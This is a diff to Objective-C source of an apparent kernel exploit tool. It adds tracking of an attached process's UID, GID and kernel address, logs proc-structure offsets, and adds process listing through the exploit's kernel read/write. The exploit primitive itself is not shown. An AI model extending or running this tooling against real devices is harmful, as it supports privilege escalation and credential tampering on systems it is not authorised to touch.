@@ -17,6 +17,9 @@ static NSString *gKREExploitFailure = @"";
 static KREExploitStage gKREExploitStage = KREExploitStageIdle;
 static pid_t gKREAttachedPID = 0;
 static NSString *gKREAttachedName = @"";
+static uint32_t gKREAttachedUID = 0;
+static uint32_t gKREAttachedGID = 0;
+static uint64_t gKREAttachedKaddr = 0;
 
 NSNotificationName const KREAttachDidChangeNotification =
     @"KREAttachDidChangeNotification";
@@ -35,16 +38,25 @@ NSString *KREEngineVersion(void) {
 }
 
 void KRESetAttachedProcess(pid_t pid, NSString *name) {
+    KRESetAttachedProcessInfo(pid, name, 0, 0, 0);
+}
+
+void KRESetAttachedProcessInfo(pid_t pid, NSString *name, uint32_t uid,
+                               uint32_t gid, uint64_t kaddr) {
     @synchronized(KREBridgeLock()) {
         gKREAttachedPID = pid > 0 ? pid : 0;
         gKREAttachedName = pid > 0 ? ([name copy] ?: @"") : @"";
+        gKREAttachedUID = pid > 0 ? uid : 0;
+        gKREAttachedGID = pid > 0 ? gid : 0;
+        gKREAttachedKaddr = pid > 0 ? kaddr : 0;
     }
     dispatch_async(dispatch_get_main_queue(), ^{
         [[NSNotificationCenter defaultCenter]
             postNotificationName:KREAttachDidChangeNotification
                           object:nil];
     });
-    KRELogFormat(@"[attach] pid=%d name=%@", pid, name ?: @"");
+    KRELogFormat(@"[attach] pid=%d name=%@ uid=%u gid=%u kaddr=0x%llx",
+        pid, name ?: @"", uid, gid, kaddr);
 }
 
 pid_t KREAttachedPID(void) {
@@ -56,6 +68,24 @@ pid_t KREAttachedPID(void) {
 NSString *KREAttachedName(void) {
     @synchronized(KREBridgeLock()) {
         return gKREAttachedName ?: @"";
+    }
+}
+
+uint32_t KREAttachedUID(void) {
+    @synchronized(KREBridgeLock()) {
+        return gKREAttachedUID;
+    }
+}
+
+uint32_t KREAttachedGID(void) {
+    @synchronized(KREBridgeLock()) {
+        return gKREAttachedGID;
+    }
+}
+
+uint64_t KREAttachedKaddr(void) {
+    @synchronized(KREBridgeLock()) {
+        return gKREAttachedKaddr;
     }
 }
 
@@ -258,8 +288,10 @@ BOOL KRERunExploit(KRELogBlock log, KREProgressBlock progress) {
     const RCDemoLayout *layout = RCDemoCurrentLayout();
     NSString *targetName = target == RCDemoTargetDuo ? @"duo" : @"legacy";
     log([NSString stringWithFormat:
-        @"layout resolved: target=%@ kernel_va_bits=%u proc_names=%u remote_lock=0x%llx",
+        @"layout resolved: target=%@ kernel_va_bits=%u proc_names=%u p_comm=0x%x p_name=0x%x p_uid=0x%x p_gid=0x%x remote_lock=0x%llx",
         targetName, layout->kernel_va_bits, layout->proc_name_count,
+        layout->proc_comm_offset, layout->proc_name_offset,
+        layout->proc_uid_offset, layout->proc_gid_offset,
         layout->tro_lock_return]);
 
     KRESetWriteAccess(NO);
@@ -330,12 +362,17 @@ BOOL KREStopExploit(KRELogBlock log) {
 
 NSArray<NSDictionary<NSString *, id> *> *
 KREListProcesses(NSString **error) {
+    return KREListProcessesMatching(nil, error);
+}
+
+NSArray<NSDictionary<NSString *, id> *> *
+KREListProcessesMatching(NSString *search, NSString **error) {
     if (!KREExploitReady()) {
         if (error) *error = @"KRW is not ready; run the exploit first";
         return nil;
     }
     NSArray<NSDictionary<NSString *, id> *> *list =
-        KRESnapshotProcesses(error);
+        KRESnapshotProcessesMatching(search, error);
     if (list) {
         KRELogFormat(@"[process] listed %lu processes via %@",
             (unsigned long)list.count, KREProcessSnapshotSource());
